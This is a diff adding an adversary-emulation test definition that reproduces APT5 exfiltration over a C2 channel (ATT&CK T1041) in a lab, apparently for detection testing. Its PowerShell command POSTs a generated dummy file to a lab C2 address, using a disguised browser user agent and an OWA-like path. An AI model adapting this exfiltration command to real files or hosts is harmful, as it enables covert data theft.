@@ -1,0 +1,37 @@
+# Custom atomic — APT5 (G1023) exfiltration over the C2 channel.
+# RoE: destination is the lab sensor (same host as the APT5 beacon), in-lab only.
+attack_technique: T1041
+display_name: "Exfiltration Over C2 Channel"
+atomic_tests:
+- name: "Send staged data to the C2 host over the beacon channel"
+  auto_generated_guid: 4a144e71-1d32-4c2d-9451-6f1c56af4e85
+  description: |
+    Reproduces APT5 exfiltration back through the existing web C2 rather than a separate
+    channel. Source: ATT&CK G1023. Uses the same lab host/port as the APT5 beacon.
+    Network evidence: outbound POST carrying a data blob to the C2 host in conn.log/http.log,
+    on the same channel as the beacon (orig_bytes elevated).
+  supported_platforms:
+  - windows
+  input_arguments:
+    c2_host:
+      type: string
+      default: 10.77.77.40
+    c2_port:
+      type: string
+      default: "8443"
+    size_mb:
+      type: string
+      default: "5"
+  executor:
+    name: powershell
+    elevation_required: false
+    command: |
+      $f = "$env:TEMP\lab_c2_exfil.dat"
+      fsutil file createnew $f ([math]::Round(#{size_mb}) * 1MB) | Out-Null
+      try {
+        Invoke-WebRequest -Uri "http://#{c2_host}:#{c2_port}/owa/upload" -Method Post `
+          -InFile $f -UseBasicParsing -TimeoutSec 60 `
+          -UserAgent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | Out-Null
+      } catch { Write-Host "exfil attempt made: $($_.Exception.Message)" }
+    cleanup_command: |
+      Remove-Item "$env:TEMP\lab_c2_exfil.dat" -ErrorAction SilentlyContinue
